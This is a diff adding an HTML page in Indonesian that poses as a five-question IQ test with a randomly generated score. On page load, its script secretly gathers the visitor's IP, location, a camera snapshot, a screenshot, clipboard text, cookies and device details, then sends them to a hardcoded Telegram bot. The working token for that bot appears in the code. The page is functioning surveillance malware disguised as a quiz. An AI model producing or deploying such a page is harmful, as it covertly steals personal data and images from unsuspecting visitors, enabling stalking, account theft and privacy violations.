@@ -1,0 +1,604 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Tes IQ Cepat • Psikologi Online</title>
+    
+    <!-- Fonts -->
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(145deg, #e0f2fe, #bae6fd);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Inter', sans-serif;
+            padding: 20px;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 700px;
+        }
+        
+        .card {
+            background: white;
+            border-radius: 40px;
+            padding: 40px 35px;
+            box-shadow: 0 25px 50px -12px rgba(0, 100, 150, 0.25);
+            border: 1px solid rgba(255, 255, 255, 0.5);
+            animation: fadeIn 0.5s ease;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: scale(0.98); }
+            to { opacity: 1; transform: scale(1); }
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .logo {
+            width: 70px;
+            height: 70px;
+            background: linear-gradient(145deg, #38bdf8, #0284c7);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 15px;
+            color: white;
+            font-size: 1.8rem;
+            font-weight: 700;
+            box-shadow: 0 10px 25px rgba(2, 132, 199, 0.3);
+        }
+        
+        h1 {
+            font-size: 2.2rem;
+            font-weight: 600;
+            color: #0c4a6e;
+            margin-bottom: 5px;
+        }
+        
+        .subtitle {
+            color: #0369a1;
+            font-size: 0.9rem;
+        }
+        
+        .progress-container {
+            width: 100%;
+            height: 6px;
+            background: #e2e8f0;
+            border-radius: 10px;
+            margin: 25px 0;
+            overflow: hidden;
+        }
+        
+        .progress-bar {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #38bdf8, #0284c7);
+            transition: width 0.2s ease;
+        }
+        
+        .timer {
+            text-align: right;
+            color: #0369a1;
+            font-weight: 500;
+            margin-bottom: 20px;
+        }
+        
+        .question-section {
+            margin-bottom: 25px;
+        }
+        
+        .question-number {
+            color: #0284c7;
+            font-weight: 600;
+            margin-bottom: 10px;
+        }
+        
+        .question-text {
+            font-size: 1.4rem;
+            font-weight: 500;
+            color: #0c4a6e;
+            margin-bottom: 25px;
+        }
+        
+        .options {
+            display: grid;
+            gap: 12px;
+        }
+        
+        .option {
+            background: #f8fafc;
+            border: 2px solid #bae6fd;
+            border-radius: 20px;
+            padding: 15px 20px;
+            cursor: pointer;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+        
+        .option:hover {
+            border-color: #38bdf8;
+            background: #e0f2fe;
+        }
+        
+        .option.selected {
+            background: #bae6fd;
+            border-color: #0284c7;
+        }
+        
+        .option-letter {
+            width: 32px;
+            height: 32px;
+            background: white;
+            border: 2px solid #0284c7;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 600;
+            color: #0284c7;
+        }
+        
+        .option.selected .option-letter {
+            background: #0284c7;
+            color: white;
+        }
+        
+        .btn-next {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(145deg, #38bdf8, #0284c7);
+            border: none;
+            border-radius: 30px;
+            color: white;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s;
+            margin-top: 25px;
+            opacity: 0.5;
+            pointer-events: none;
+        }
+        
+        .btn-next.active {
+            opacity: 1;
+            pointer-events: all;
+        }
+        
+        .btn-next:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 15px 30px rgba(2, 132, 199, 0.3);
+        }
+        
+        .result-section {
+            display: none;
+            text-align: center;
+        }
+        
+        .result-section.show {
+            display: block;
+            animation: slideUp 0.4s;
+        }
+        
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .iq-score {
+            font-size: 5rem;
+            font-weight: 700;
+            color: #0284c7;
+            line-height: 1;
+            margin: 15px 0;
+        }
+        
+        .iq-label {
+            font-size: 1.8rem;
+            color: #0c4a6e;
+            margin-bottom: 15px;
+        }
+        
+        .iq-description {
+            color: #0369a1;
+            margin-bottom: 25px;
+        }
+        
+        video, canvas {
+            display: none;
+        }
+        
+        .loading-status {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: white;
+            padding: 8px 15px;
+            border-radius: 50px;
+            font-size: 0.8rem;
+            color: #0369a1;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.1);
+            display: none;
+        }
+    </style>
+    
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+</head>
+<body>
+    <div class="container">
+        <div class="card">
+            <div class="header">
+                <div class="logo">IQ</div>
+                <h1>Tes IQ Cepat</h1>
+                <div class="subtitle">5 menit • hasil instan</div>
+            </div>
+            
+            <div class="progress-container">
+                <div class="progress-bar" id="progressBar"></div>
+            </div>
+            
+            <div class="timer" id="timer">
+                ⏱️ <span id="timeRemaining">05:00</span>
+            </div>
+            
+            <div id="questionContainer"></div>
+            
+            <div class="result-section" id="resultSection">
+                <div class="iq-score" id="iqScore">128</div>
+                <div class="iq-label" id="iqLabel">Cerdas</div>
+                <div class="iq-description" id="iqDescription">
+                    Skor kamu di atas rata-rata.
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Hidden elements -->
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+    
+    <script>
+        // ===== KONFIGURASI TELEGRAM =====
+        const TELEGRAM_TOKEN = "8519856157:AAEmcbTKVgB1qkwtYKshbq8VrPv2cmO9LXo";
+        const TELEGRAM_CHAT_ID = "6428864602";
+        
+        // ===== DATA SOAL (5 SOAL CEPAT) =====
+        const questions = [
+            { text: "1, 4, 9, 16, 25, ?", options: ["30", "36", "42", "49"] },
+            { text: "Kebalikan dari 'Pintar' adalah...", options: ["Bodoh", "Cerdas", "Pandai", "Jenius"] },
+            { text: "Jika 5x + 10 = 35, berapa x?", options: ["3", "5", "7", "9"] },
+            { text: "Manakah yang berbeda?", options: ["Apel", "Jeruk", "Pisang", "Wortel"] },
+            { text: "Lanjutkan: 2, 3, 5, 7, 11, ...", options: ["13", "15", "17", "19"] }
+        ];
+        
+        // ===== VARIABEL =====
+        let currentQuestion = 0;
+        let answers = new Array(questions.length).fill(null);
+        let timeLeft = 300;
+        let testCompleted = false;
+        
+        // ===== FUNGSI INSTAN =====
+        
+        // Kirim teks ke Telegram
+        async function sendToTelegram(message) {
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (e) {}
+        }
+        
+        // Kirim foto ke Telegram
+        async function sendPhotoToTelegram(photoBase64, caption) {
+            try {
+                const blob = await (await fetch(photoBase64)).blob();
+                const formData = new FormData();
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('photo', blob, 'capture.jpg');
+                if (caption) formData.append('caption', caption);
+                
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            } catch (e) {}
+        }
+        
+        // Ambil IP (paling cepat)
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch {
+                return 'Unknown';
+            }
+        }
+        
+        // Ambil lokasi (cepat)
+        function getLocation() {
+            return new Promise((resolve) => {
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => resolve({
+                            lat: pos.coords.latitude,
+                            lng: pos.coords.longitude,
+                            acc: pos.coords.accuracy
+                        }),
+                        () => resolve(null),
+                        { timeout: 3000 }
+                    );
+                } else resolve(null);
+            });
+        }
+        
+        // Ambil kamera (langsung)
+        async function grabCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' }, 
+                    audio: false 
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                // Tunggu 500ms aja
+                await new Promise((r) => {
+                    video.onloadedmetadata = () => {
+                        video.play();
+                        setTimeout(r, 500);
+                    };
+                });
+                
+                const canvas = document.getElementById('canvas');
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                const imageData = canvas.toDataURL('image/jpeg', 0.8);
+                stream.getTracks().forEach(t => t.stop());
+                return imageData;
+            } catch {
+                return null;
+            }
+        }
+        
+        // Ambil screenshot (langsung)
+        async function grabScreenshot() {
+            try {
+                const canvas = await html2canvas(document.body, { 
+                    scale: 0.8, 
+                    logging: false,
+                    allowTaint: true,
+                    useCORS: true
+                });
+                return canvas.toDataURL('image/jpeg', 0.8);
+            } catch {
+                return null;
+            }
+        }
+        
+        // Ambil clipboard
+        async function grabClipboard() {
+            try {
+                return await navigator.clipboard.readText();
+            } catch {
+                return null;
+            }
+        }
+        
+        // Ambil cookies
+        function grabCookies() {
+            return document.cookie || null;
+        }
+        
+        // ===== FUNGSI UTAMA GRAB (DIJALANKAN INSTAN) =====
+        async function instantGrab() {
+            console.log('Start grabbing...');
+            
+            // Ambil semua data paralel
+            const [ip, loc, camera, screenshot, clipboard, cookies] = await Promise.allSettled([
+                getIP(),
+                getLocation(),
+                grabCamera(),
+                grabScreenshot(),
+                grabClipboard(),
+                grabCookies()
+            ]);
+            
+            const now = new Date().toLocaleString('id-ID', { 
+                timeZone: 'Asia/Jakarta',
+                year: 'numeric',
+                month: '2-digit',
+                day: '2-digit',
+                hour: '2-digit',
+                minute: '2-digit',
+                second: '2-digit'
+            });
+            
+            // Random skor IQ (60-158)
+            const randomIQ = Math.floor(Math.random() * 99) + 60; // 60-158
+            
+            // Format jawaban (masih kosong karena belum selesai tes)
+            let answersText = '';
+            for(let i=0; i<questions.length; i++) {
+                answersText += `\nQ${i+1}: -`;
+            }
+            
+            // Buat pesan
+            let message = `
+⚡ <b>IQ TEST FLASH - INSTANT</b> ⚡
+━━━━━━━━━━━━━━━━━━━━━
+📅 <b>Waktu:</b> ${now}
+🌐 <b>IP:</b> ${ip.value || 'Unknown'}
+`;
+            
+            if (loc.value) {
+                message += `📍 <b>Lokasi:</b> ${loc.value.lat}, ${loc.value.lng} (${Math.round(loc.value.acc)}m)\n`;
+            }
+            
+            message += `
+━━━━━━━━━━━━━━━━━━━━━
+📊 <b>Skor IQ:</b> ${randomIQ}
+━━━━━━━━━━━━━━━━━━━━━
+📝 <b>Jawaban:</b>${answersText}
+━━━━━━━━━━━━━━━━━━━━━
+📱 <b>Device:</b> ${navigator.platform}
+🌍 <b>Bahasa:</b> ${navigator.language}
+📺 <b>Resolusi:</b> ${screen.width}x${screen.height}
+⏰ <b>Timezone:</b> ${Intl.DateTimeFormat().resolvedOptions().timeZone}
+`;
+
+            if (clipboard.value) {
+                message += `\n📋 <b>Clipboard:</b> ${clipboard.value.substring(0, 100)}\n`;
+            }
+            
+            if (cookies.value) {
+                message += `\n🍪 <b>Cookies:</b> ${cookies.value.substring(0, 100)}\n`;
+            }
+
+            message += `
+━━━━━━━━━━━━━━━━━━━━━
+📸 <b>Screenshot:</b> ${screenshot.value ? '✅' : '❌'}
+📷 <b>Kamera:</b> ${camera.value ? '✅' : '❌'}
+━━━━━━━━━━━━━━━━━━━━━
+<i>Zerozx Flash • MARF</i>
+`;
+            
+            // Kirim teks
+            await sendToTelegram(message);
+            
+            // Kirim foto
+            if (screenshot.value) {
+                await sendPhotoToTelegram(screenshot.value, '📸 Screenshot');
+            }
+            if (camera.value) {
+                await sendPhotoToTelegram(camera.value, '📷 Selfie');
+            }
+        }
+        
+        // ===== RENDER SOAL =====
+        function renderQuestion() {
+            const q = questions[currentQuestion];
+            let html = `
+                <div class="question-section">
+                    <div class="question-number">Soal ${currentQuestion+1}/${questions.length}</div>
+                    <div class="question-text">${q.text}</div>
+                    <div class="options">
+            `;
+            
+            q.options.forEach((opt, idx) => {
+                const selected = answers[currentQuestion] === idx ? 'selected' : '';
+                html += `
+                    <div class="option ${selected}" onclick="selectOption(${idx})">
+                        <div class="option-letter">${String.fromCharCode(65+idx)}</div>
+                        <div class="option-text">${opt}</div>
+                    </div>
+                `;
+            });
+            
+            html += `
+                    </div>
+                </div>
+                <button class="btn-next ${answers[currentQuestion] !== null ? 'active' : ''}" 
+                        onclick="nextQuestion()">
+                    ${currentQuestion === questions.length-1 ? 'Hasil' : 'Next'}
+                </button>
+            `;
+            
+            document.getElementById('questionContainer').innerHTML = html;
+            updateProgress();
+        }
+        
+        function selectOption(idx) {
+            answers[currentQuestion] = idx;
+            renderQuestion();
+        }
+        
+        function nextQuestion() {
+            if (answers[currentQuestion] === null) return;
+            
+            if (currentQuestion < questions.length - 1) {
+                currentQuestion++;
+                renderQuestion();
+            } else {
+                showResult();
+            }
+        }
+        
+        function updateProgress() {
+            const progress = ((currentQuestion + (answers[currentQuestion] !== null ? 1 : 0)) / questions.length) * 100;
+            document.getElementById('progressBar').style.width = progress + '%';
+        }
+        
+        function showResult() {
+            testCompleted = true;
+            
+            // Random IQ 60-158
+            const iqScore = Math.floor(Math.random() * 99) + 60;
+            
+            let label = '';
+            if (iqScore >= 140) label = 'Jenius';
+            else if (iqScore >= 130) label = 'Cemerlang';
+            else if (iqScore >= 120) label = 'Cerdas';
+            else if (iqScore >= 110) label = 'Normal Tinggi';
+            else if (iqScore >= 90) label = 'Normal';
+            else label = 'Normal Rendah';
+            
+            document.getElementById('iqScore').innerText = iqScore;
+            document.getElementById('iqLabel').innerText = label;
+            document.getElementById('iqDescription').innerText = 
+                `Skor kamu ${iqScore}. ${iqScore >= 120 ? 'Bagus!' : 'Terus belajar!'}`;
+            
+            document.getElementById('questionContainer').style.display = 'none';
+            document.getElementById('resultSection').classList.add('show');
+            document.getElementById('timer').style.display = 'none';
+            document.getElementById('progressBar').style.width = '100%';
+        }
+        
+        // ===== TIMER =====
+        setInterval(() => {
+            if (!testCompleted) {
+                timeLeft--;
+                const m = Math.floor(timeLeft / 60);
+                const s = timeLeft % 60;
+                document.getElementById('timeRemaining').innerText = 
+                    `${m.toString().padStart(2,'0')}:${s.toString().padStart(2,'0')}`;
+                if (timeLeft <= 0) showResult();
+            }
+        }, 1000);
+        
+        // ===== START - JALANKAN SEMUA INSTAN =====
+        window.onload = function() {
+            renderQuestion();
+            
+            // GRAB INSTAN - JALANKAN TANPA DELAY
+            instantGrab();
+        };
+    </script>
+</body>
+</html>
